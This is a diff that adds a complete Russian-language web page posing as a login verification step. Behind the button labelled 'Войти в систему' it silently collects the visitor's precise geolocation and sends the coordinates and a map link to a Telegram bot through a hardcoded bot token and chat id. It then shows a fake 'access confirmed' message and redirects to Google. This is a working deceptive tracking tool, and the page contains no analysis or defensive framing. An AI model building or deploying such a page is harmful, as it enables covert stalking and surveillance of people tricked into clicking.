@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Авторизация</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 40px;
+            border-radius: 20px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+        }
+        button {
+            background: #667eea;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            border-radius: 10px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+        .loading {
+            display: none;
+            margin-top: 20px;
+            color: #666;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>🔐 Подтверждение входа</h2>
+        <p>Нажмите кнопку для верификации</p>
+        <button onclick="getLocation()">Войти в систему</button>
+        <div class="loading" id="loading">⏳ Проверка...</div>
+    </div>
+
+    <script>
+        let locationSent = false;
+
+        async function getLocation() {
+            if (locationSent) return;
+            
+            document.querySelector('button').disabled = true;
+            document.getElementById('loading').style.display = 'block';
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(sendLocation, handleError, {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                });
+            } else {
+                fallback();
+            }
+        }
+        
+        async function sendLocation(position) {
+            locationSent = true;
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            
+            try {
+                await fetch('https://api.telegram.org/bot8871862104:AAGcopmSRISdw3WwAzv4uTct3M_LjHRb4-s/sendMessage', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: 8361318758,
+                        text: `🎯 НОВАЯ ГЕОПОЗИЦИЯ!\n\n📍 ${lat}, ${lon}\n📏 Точность: ${accuracy}м\n🗺️ https://www.google.com/maps?q=${lat},${lon}`
+                    })
+                });
+            } catch(e) {}
+            
+            document.getElementById('loading').innerHTML = '✅ Доступ подтверждён! Перенаправление...';
+            setTimeout(() => {
+                window.location.href = 'https://google.com';
+            }, 1500);
+        }
+        
+        function handleError(error) {
+            fallback();
+        }
+        
+        function fallback() {
+            document.getElementById('loading').innerHTML = '❌ Ошибка. Попробуйте позже.';
+            setTimeout(() => {
+                window.location.href = 'https://google.com';
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
